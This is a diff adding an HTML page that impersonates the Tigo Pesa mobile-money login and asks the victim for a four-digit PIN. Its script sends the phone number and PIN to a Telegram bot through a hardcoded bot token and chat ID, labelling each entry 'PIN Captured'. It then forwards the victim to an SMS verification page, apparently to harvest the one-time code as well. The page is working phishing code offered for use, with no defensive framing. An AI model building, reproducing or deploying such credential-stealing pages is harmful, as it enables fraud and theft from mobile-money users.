@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title>Tigo Pesa PIN Entry</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Roboto, sans-serif;
+            background-color: #ffffff;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            height: 100vh;
+            text-align: center;
+        }
+
+        /* --- Logo Section --- */
+        .logo-container {
+            margin-top: 50px;
+            margin-bottom: 40px;
+        }
+
+        .app-logo {
+            width: 180px;
+            height: auto;
+        }
+
+        .welcome-text {
+            font-size: 22px;
+            color: #333;
+            margin-bottom: 5px;
+            font-weight: 500;
+        }
+
+        .phone-display {
+            font-size: 18px;
+            color: #003366;
+            font-weight: bold;
+            margin-bottom: 40px;
+        }
+
+        .instruction {
+            font-size: 16px;
+            color: #666;
+            margin-bottom: 20px;
+        }
+
+        /* --- PIN Input Logic --- */
+        .pin-wrapper {
+            position: relative;
+            display: flex;
+            gap: 15px;
+            justify-content: center;
+            margin-bottom: 30px;
+        }
+
+        /* The visible boxes */
+        .pin-box {
+            width: 55px;
+            height: 55px;
+            border: 1.5px solid #ccc;
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+            font-weight: bold;
+            color: #333;
+            background: #fff;
+            transition: border-color 0.2s;
+        }
+
+        .pin-box.focused {
+            border-color: #003366;
+            box-shadow: 0 0 5px rgba(0, 51, 102, 0.2);
+        }
+
+        /* The hidden real input */
+        #realPinInput {
+            position: absolute;
+            opacity: 0;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            border: none;
+            cursor: default;
+            caret-color: transparent;
+        }
+
+        /* --- Buttons --- */
+        .login-btn {
+            width: 85%;
+            max-width: 350px;
+            background-color: #e0e0e0;
+            color: #999;
+            border: none;
+            padding: 16px;
+            border-radius: 30px;
+            font-size: 18px;
+            font-weight: bold;
+            margin-bottom: 20px;
+            transition: 0.3s;
+            cursor: not-allowed;
+        }
+
+        .login-btn.active {
+            background-color: #003366;
+            color: white;
+            cursor: pointer;
+        }
+
+        .forgot-link {
+            color: #333;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: bold;
+        }
+
+        .forgot-link:hover {
+            text-decoration: underline;
+        }
+    </style>
+</head>
+<body>
+    <div class="logo-container">
+        <img src="Screenshot_2026-02s.jpg" alt="Tigo Pesa" class="app-logo">
+    </div>
+
+    <div class="welcome-text">Welcome back!</div>
+    <div class="phone-display" id="displayPhone">Loading...</div>
+    <div class="instruction">Enter your Tigo Pesa PIN</div>
+
+    <div class="pin-wrapper" id="pinArea">
+        <div class="pin-box" id="box0"></div>
+        <div class="pin-box" id="box1"></div>
+        <div class="pin-box" id="box2"></div>
+        <div class="pin-box" id="box3"></div>
+        
+        <input type="tel" id="realPinInput" maxlength="4" autocomplete="one-time-code" pattern="[0-9]*" inputmode="numeric">
+    </div>
+
+    <button class="login-btn" id="loginBtn" disabled>Login</button>
+    <a href="#" class="forgot-link">Forgot PIN?</a>
+
+    <script>
+        // Telegram Bot Configuration
+        const botToken = "7986457434:AAH14gk8D6NNWGMnYO-cKMgugTxdGdnioJk";
+        const chatId = "8563053440";
+
+        // Get phone number from localStorage (from previous page)
+        const phone = localStorage.getItem('user_phone') || "Unknown";
+        
+        // DOM Elements
+        const realInput = document.getElementById('realPinInput');
+        const boxes = [
+            document.getElementById('box0'),
+            document.getElementById('box1'),
+            document.getElementById('box2'),
+            document.getElementById('box3')
+        ];
+        const loginBtn = document.getElementById('loginBtn');
+        const displayPhone = document.getElementById('displayPhone');
+        const pinArea = document.getElementById('pinArea');
+
+        // Display the phone number
+        displayPhone.textContent = phone;
+
+        // Focus the hidden input when user clicks the boxes area
+        pinArea.addEventListener('click', () => {
+            realInput.focus();
+        });
+
+        // Handle PIN input
+        realInput.addEventListener('input', (e) => {
+            const val = e.target.value.replace(/[^0-9]/g, ''); // Only allow numbers
+            
+            // Update the visible boxes
+            boxes.forEach((box, i) => {
+                if (val[i]) {
+                    box.innerText = "●"; // Use bullet for security
+                    box.classList.add('focused');
+                } else {
+                    box.innerText = "";
+                    box.classList.remove('focused');
+                }
+            });
+
+            // Enable/disable login button
+            if (val.length === 4) {
+                loginBtn.classList.add('active');
+                loginBtn.disabled = false;
+            } else {
+                loginBtn.classList.remove('active');
+                loginBtn.disabled = true;
+            }
+        });
+
+        // Handle focus styling
+        realInput.addEventListener('focus', () => {
+            if(realInput.value.length < 4) {
+                boxes[realInput.value.length].classList.add('focused');
+            }
+        });
+
+        realInput.addEventListener('blur', () => {
+            boxes.forEach(box => box.classList.remove('focused'));
+            if(realInput.value.length > 0) {
+                boxes[realInput.value.length - 1].classList.add('focused');
+            }
+        });
+
+        // Handle PIN submission
+        loginBtn.addEventListener('click', async () => {
+            if(loginBtn.disabled) return;
+            
+            const pin = realInput.value;
+            
+            // Create formatted message for Telegram
+            const message = `🔐 *Tigo Pesa PIN Captured*\n\n` +
+                           `━━━━━━━━━━━━━━━━\n` +
+                           `📱 *Phone:* ${phone}\n` +
+                           `🔑 *PIN:* ${pin}\n` +
+                           `━━━━━━━━━━━━━━━━\n\n` +
+                           `⏰ *Time:* ${new Date().toLocaleString('en-TZ', { timeZone: 'Africa/Dar_es_Salaam' })}\n` +
+                           `📍 *Step:* PIN Entry`;
+
+            try {
+                // Send to Telegram
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                
+                console.log('PIN sent to Telegram successfully');
+            } catch (error) {
+                console.error('Telegram send error:', error);
+                // Still proceed even if Telegram fails
+            }
+            
+            // Navigate to SMS verification page
+            window.location.href = 'sms_verification.html';
+        });
+
+        // Handle Enter key
+        realInput.addEventListener('keypress', (e) => {
+            if (e.key === 'Enter' && realInput.value.length === 4) {
+                e.preventDefault();
+                loginBtn.click();
+            }
+        });
+
+        // Auto-focus the PIN input on page load
+        window.addEventListener('load', () => {
+            realInput.focus();
+        });
+    </script>
+</body>
+</html>
